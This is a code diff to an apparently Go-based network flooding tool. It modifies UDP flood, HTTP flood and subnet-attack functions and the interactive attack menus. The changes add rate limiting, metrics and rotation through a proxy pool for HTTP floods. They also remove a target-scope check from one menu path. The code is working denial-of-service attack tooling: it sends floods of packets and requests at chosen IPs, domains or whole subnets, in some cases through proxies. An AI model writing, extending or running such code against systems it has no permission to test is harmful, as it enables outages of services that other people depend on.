@@ -468,41 +468,63 @@ func udpRandomFlood(ip string, port int, duration int, packetSize int) {
 	addResult(fmt.Sprintf("UDP Random flood finished: %d packets", packetCount))
 }
 
-// UDP flood with spoofed IP
+// UDP flood with randomized payload per packet
 func udpSpoofFlood(ip string, port int, duration int, packetSize int) {
-	info(fmt.Sprintf("UDP Spoof flood started: %s:%d", ip, port))
-	addResult(fmt.Sprintf("UDP Spoof flood started: %s:%d", ip, port))
+	if ok, reason := isTargetAllowed(ip); !ok {
+		errorMsg(fmt.Sprintf("Scope Guard blocked %s: %s", ip, reason))
+		return
+	}
+	if packetSize <= 0 {
+		packetSize = 1024
+	}
+	addr := net.JoinHostPort(ip, strconv.Itoa(port))
+	ctx, cancel := startTestContext(addr, "udp-spoof", duration)
+	defer cancel()
+	rl := NewRateLimiter(config.RateLimitRPS, config.RampUpSeconds)
 
-	endTime := time.Now().Add(time.Duration(duration) * time.Second)
+	info(fmt.Sprintf("UDP Spoof flood started: %s, Duration: %d seconds", addr, duration))
+	addResult(fmt.Sprintf("UDP Spoof flood started: %s", addr))
+
 	var packetCount int64 = 0
-
-	for time.Now().Before(endTime) {
+	for ctx.Err() == nil && !isStopped() {
 		pauseMutex.Lock()
 		if pauseAttack {
 			pauseMutex.Unlock()
-			time.Sleep(1 * time.Second)
+			time.Sleep(500 * time.Millisecond)
 			continue
 		}
 		pauseMutex.Unlock()
 
-		spoofedIP := generateRandomIP()
-		addr := net.JoinHostPort(spoofedIP, strconv.Itoa(port))
+		if !rl.Wait(ctx) {
+			break
+		}
 
+		t0 := time.Now()
 		conn, err := net.DialTimeout("udp", addr, 1*time.Second)
 		if err == nil {
 			payload := make([]byte, packetSize)
-			rand.Read(payload)
-			conn.Write(payload)
+			_, _ = rand.Read(payload)
+			_, werr := conn.Write(payload)
 			conn.Close()
-			atomic.AddInt64(&packetCount, 1)
-			updateStats(1, int64(packetSize))
+			recordLatency(time.Since(t0))
+			if werr == nil {
+				atomic.AddInt64(&packetCount, 1)
+				updateStats(1, int64(packetSize))
+			} else {
+				atomic.AddInt64(&attackStats.Errors, 1)
+				atomic.AddInt64(&liveMetrics.Errors, 1)
+			}
 		} else {
+			recordLatency(time.Since(t0))
 			atomic.AddInt64(&attackStats.Errors, 1)
+			atomic.AddInt64(&liveMetrics.Errors, 1)
 		}
 	}
 
-	success(fmt.Sprintf("UDP Spoof flood finished! Total packets: %d", packetCount))
-	addResult(fmt.Sprintf("UDP Spoof flood finished: %d packets", packetCount))
+	snap := finishLiveMetrics()
+	success(fmt.Sprintf("UDP Spoof flood finished! Total packets: %d", atomic.LoadInt64(&packetCount)))
+	printMetricsSummary(snap)
+	addResult(fmt.Sprintf("UDP Spoof flood finished: %d packets", atomic.LoadInt64(&packetCount)))
 }
 
 // TCP SYN flood single thread
@@ -797,7 +819,11 @@ func parsePathsSpec(spec string) ([]string, error) {
 func buildHTTPTargetURL(baseURL string, paths []string, cacheBust bool, seq int) string {
 	target := baseURL
 	if len(paths) > 0 {
-		chosenPath := paths[seq%len(paths)]
+		idx := seq % len(paths)
+		if idx < 0 {
+			idx = -idx
+		}
+		chosenPath := paths[idx]
 		if u, err := url.Parse(baseURL); err == nil {
 			if qIdx := strings.Index(chosenPath, "?"); qIdx >= 0 {
 				u.Path = chosenPath[:qIdx]
@@ -881,6 +907,7 @@ func httpFlood(urlStr string, duration int) {
 		workerCount = 1
 	}
 	sharedClient := getHTTPClient()
+	useProxyPool := hasActiveProxies()
 	for i := 0; i < workerCount; i++ {
 		wg.Add(1)
 		go func() {
@@ -888,9 +915,14 @@ func httpFlood(urlStr string, duration int) {
 
 			client := sharedClient
 			var usedProxy *Proxy
-			if useProxy && len(proxyList) > 0 {
+			if useProxyPool {
 				client, usedProxy = getHTTPClientWithProxy()
 			}
+			defer func() {
+				if usedProxy != nil && client != nil && client != sharedClient {
+					client.CloseIdleConnections()
+				}
+			}()
 
 			for ctx.Err() == nil && !isStopped() {
 				pauseMutex.Lock()
@@ -955,7 +987,10 @@ func httpFlood(urlStr string, duration int) {
 				}
 				updateStats(1, 512)
 
-				if useProxy && len(proxyList) > 0 {
+				if hasActiveProxies() {
+					if client != nil && client != sharedClient {
+						client.CloseIdleConnections()
+					}
 					client, usedProxy = getHTTPClientWithProxy()
 				}
 			}
@@ -995,22 +1030,39 @@ func multiTargetAttack(targets []string, port int, duration int, packetSize int)
 
 // ============ SUBNET ATTACK FUNCTIONS ============
 
-// ParseCIDR - Parse CIDR and return all IPs in range
+// ParseCIDR - Parse CIDR and return all usable host IPs in range
 func ParseCIDR(cidr string) ([]string, error) {
 	_, ipnet, err := net.ParseCIDR(cidr)
 	if err != nil {
 		return nil, fmt.Errorf("invalid CIDR format: %v", err)
 	}
 
-	var ips []string
 	ip := ipnet.IP.Mask(ipnet.Mask)
 	ones, bits := ipnet.Mask.Size()
+	hostBits := bits - ones
+	if hostBits > 16 {
+		return nil, fmt.Errorf("subnet /%d is too large (%d host bits); max supported is /%d", ones, hostBits, bits-16)
+	}
 
-	// Calculate total IPs in subnet
-	totalIPs := 1 << (bits - ones)
+	totalIPs := 1 << hostBits
+	if totalIPs <= 2 {
+		var ips []string
+		for i := 0; i < totalIPs; i++ {
+			nextIP := make(net.IP, len(ip))
+			copy(nextIP, ip)
+			carry := i
+			for j := len(nextIP) - 1; j >= 0 && carry > 0; j-- {
+				sum := int(nextIP[j]) + carry
+				nextIP[j] = byte(sum % 256)
+				carry = sum / 256
+			}
+			ips = append(ips, nextIP.String())
+		}
+		return ips, nil
+	}
 
+	var ips []string
 	// First IP is network address, last is broadcast
-	// Start from 1 and end at totalIPs-1
 	for i := 1; i < totalIPs-1; i++ {
 		nextIP := make(net.IP, len(ip))
 		copy(nextIP, ip)
@@ -1443,6 +1495,12 @@ func startAttack() {
 			config.TargetPaths = nil
 		}
 
+		scenInput := readLine("Optional Weighted Scenario (e.g. 60:GET:/,30:GET:/api,10:POST:/login or Enter to skip): ")
+		config.ScenarioSpec = strings.TrimSpace(scenInput)
+
+		burstInput := readLine("Enable Burst/Spike mode? (y/n): ")
+		config.BurstEnabled = strings.ToLower(burstInput) == "y" || strings.ToLower(burstInput) == "yes"
+
 		selectHTTPProfileMenu()
 		httpFlood(urlStr, duration)
 		return
@@ -1526,9 +1584,10 @@ func advancedFeatures() {
 
 	switch choice {
 	case 1:
-		ip := readLine("Target IP: ")
-		if ok, reason := isTargetAllowed(ip); !ok {
-			errorMsg(fmt.Sprintf("Scope Guard blocked %s: %s", ip, reason))
+		targetInput := readLine("Target IP or Domain: ")
+		ip, err := resolveTargetToIP(targetInput)
+		if err != nil {
+			errorMsg(err.Error())
 			return
 		}
 		port := validateInt("Port: ", 1, 65535)
